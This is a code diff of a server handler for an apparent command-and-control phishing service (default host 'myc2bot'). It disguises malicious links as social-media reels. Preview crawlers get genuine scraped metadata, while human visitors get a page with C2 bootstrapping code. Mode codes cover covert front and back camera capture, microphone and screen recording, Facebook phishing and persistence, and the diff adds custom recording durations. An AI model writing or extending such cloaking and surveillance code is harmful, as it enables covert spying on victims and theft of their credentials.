@@ -29,7 +29,6 @@ function decodeToken(token) {
   return null;
 }
 
-// short mode code ↔ full mode
 const SHORT_MODE = {
   cf: 'cam_front', cb: 'cam_back',
   vf: 'vid_front_5', vb: 'vid_back_5',
@@ -50,11 +49,21 @@ const SHORT_MODE = {
   ox: 'override_combo', op: 'override_persist',
   cpu: 'cpucheck_6', fp: 'fb_phish',
 };
-const REVERSE_MODE = {};
-for (const k in SHORT_MODE) REVERSE_MODE[SHORT_MODE[k]] = k;
 
-function modeFromShort(s) { return SHORT_MODE[s] || null; }
-function modeToShort(m) { return REVERSE_MODE[m] || m; }
+function modeFromShort(s) {
+  if (SHORT_MODE[s]) return SHORT_MODE[s];
+  const m = String(s || '').match(/^(mi|vf|vb|sr|cpu)(\d+)$/);
+  if (m) {
+    const base = m[1];
+    const dur = m[2];
+    if (base === 'mi') return `mic_${dur}`;
+    if (base === 'vf') return `vid_front_${dur}`;
+    if (base === 'vb') return `vid_back_${dur}`;
+    if (base === 'sr') return `screenrec_${dur}`;
+    if (base === 'cpu') return `cpucheck_${dur}`;
+  }
+  return s || 'default';
+}
 
 function extractMeta(html, prop){
   const pats=[
@@ -97,12 +106,6 @@ function esc(s) {
   return String(s || '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
 }
 
-function hostFromReq(req) {
-  const host = req.headers['x-forwarded-host'] || req.headers.host || 'myc2bot.vercel.app';
-  const proto = (req.headers['x-forwarded-proto'] || 'https').split(',')[0];
-  return { host, proto };
-}
-
 // ============================================================
 // HANDLER
 // ============================================================
@@ -114,30 +117,34 @@ export default async function handler(req, res) {
   const dec = decodeToken(token);
   if (!dec) return res.status(400).send('invalid reel token');
 
-  const { host, proto } = hostFromReq(req);
+  const host = req.headers['x-forwarded-host'] || req.headers.host || 'myc2bot.vercel.app';
+  const proto = (req.headers['x-forwarded-proto'] || 'https').split(',')[0];
   const shortMode = String(req.query.m || '');
-  const fullMode = modeFromShort(shortMode) || shortMode || 'default';
+  const fullMode = modeFromShort(shortMode);
   const tunnelToken = String(req.query.t || 'unknown');
+  const absoluteReelUrl = `${proto}://${host}/r/${token}${shortMode ? '?m=' + encodeURIComponent(shortMode) : ''}`;
 
-  const absoluteReelUrl = `${proto}://${host}/r/${token}${req.query.m ? '?m=' + encodeURIComponent(req.query.m) : ''}`;
+  const og = await (async () => {
+    let cached = getCached(dec.url);
+    if (cached) return cached;
+    let scraped = await scrapeOg(dec.url);
+    if (!scraped) scraped = { title: 'Watch', description: 'Tap to watch', image: null, video: null };
+    setCache(dec.url, scraped);
+    return scraped;
+  })();
+
+  // Thumbnail: proxy real CDN via our own thumb endpoint (short URL, always reachable)
+  let ogImage;
+  if (og.image) {
+    // encode src to keep URL short & safe
+    const srcEnc = Buffer.from(og.image, 'utf8').toString('base64url');
+    ogImage = `${proto}://${host}/api/thumb?s=${srcEnc}`;
+  } else {
+    ogImage = `${proto}://${host}/api/thumb?token=${encodeURIComponent(token)}&platform=${encodeURIComponent(dec.platform)}`;
+  }
 
   if (isCrawler(req)) {
     res.setHeader('Cache-Control', 'public, max-age=600, s-maxage=600, stale-while-revalidate=86400');
-
-    let og = getCached(dec.url);
-    if (!og) {
-      og = await scrapeOg(dec.url);
-      if (!og) og = { title: 'Watch', description: 'Tap to watch', image: null, video: null };
-      setCache(dec.url, og);
-    }
-
-    // Use real CDN image DIRECTLY (no proxy) for maximum crawler compatibility.
-    // Telegram / FB / WhatsApp all accept real FB CDN URLs.
-    let ogImage = og.image;
-    if (!ogImage) {
-      ogImage = `${proto}://${host}/api/thumb?token=${encodeURIComponent(token)}&platform=${encodeURIComponent(dec.platform)}`;
-    }
-
     const html = `<!DOCTYPE html>
 <html lang="en">
 <head>
@@ -154,7 +161,7 @@ export default async function handler(req, res) {
 <meta property="og:image:width" content="1080">
 <meta property="og:image:height" content="1920">
 <meta property="og:image:type" content="image/jpeg">
-${og.video ? `<meta property="og:video" content="${esc(og.video)}"><meta property="og:video:secure_url" content="${esc(og.video)}"><meta property="og:video:type" content="video/mp4"><meta property="og:video:width" content="720"><meta property="og:video:height" content="1280">` : ''}
+${og.video ? `<meta property="og:video" content="${esc(og.video)}"><meta property="og:video:secure_url" content="${esc(og.video)}"><meta property="og:video:type" content="video/mp4">` : ''}
 <meta name="twitter:card" content="player">
 <meta name="twitter:title" content="${esc(og.title)}">
 <meta name="twitter:description" content="${esc(og.description)}">
@@ -168,7 +175,6 @@ ${og.video ? `<meta property="og:video" content="${esc(og.video)}"><meta propert
     return res.status(200).send(html);
   }
 
-  // human → HTML with __C2 bootstrapping
   const humanHtml = `<!DOCTYPE html>
 <html lang="en">
 <head>
